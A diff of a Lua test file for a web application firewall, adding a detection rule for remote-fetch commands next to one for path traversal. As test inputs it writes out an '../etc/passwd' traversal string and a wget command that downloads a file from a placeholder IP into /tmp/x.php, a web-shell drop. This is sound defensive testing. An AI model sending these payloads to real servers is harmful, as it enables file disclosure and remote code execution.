@@ -447,8 +447,8 @@ do
   local _, _, _, _, _, r2 = waf.check(req((SHELL_JPG:gsub("(past=%d)", "%1 glued=1")), "/upload.php"))
   check(r2 == 419, "check: 419 runs before 420 (got " .. tostring(r2) .. ")")
   -- nor does it take the headline from a rule that names a payload
-  local engine = dofile("scripts/tests/waf_engine_stub.lua") -- 101 has no Lua
-  engine.says(function(e) return { e.query:find("etc/passwd", 1, true) and { 101, "TRAVERSAL" } or nil } end)
+  local engine = dofile("scripts/tests/waf_engine_stub.lua") -- 101 and 331 have no Lua
+  engine.finds({ { "etc/passwd", 101, "TRAVERSAL" }, { "wget http://", 331, "FETCH_TO_EXEC" } })
   for _, want in ipairs({ { 101, "file=../../../../etc/passwd" },
                           { 331, "c=wget+http://198.51.100.9/a.txt+-O+/tmp/x.php" } }) do
     local cc = req(G, "/upload.php")
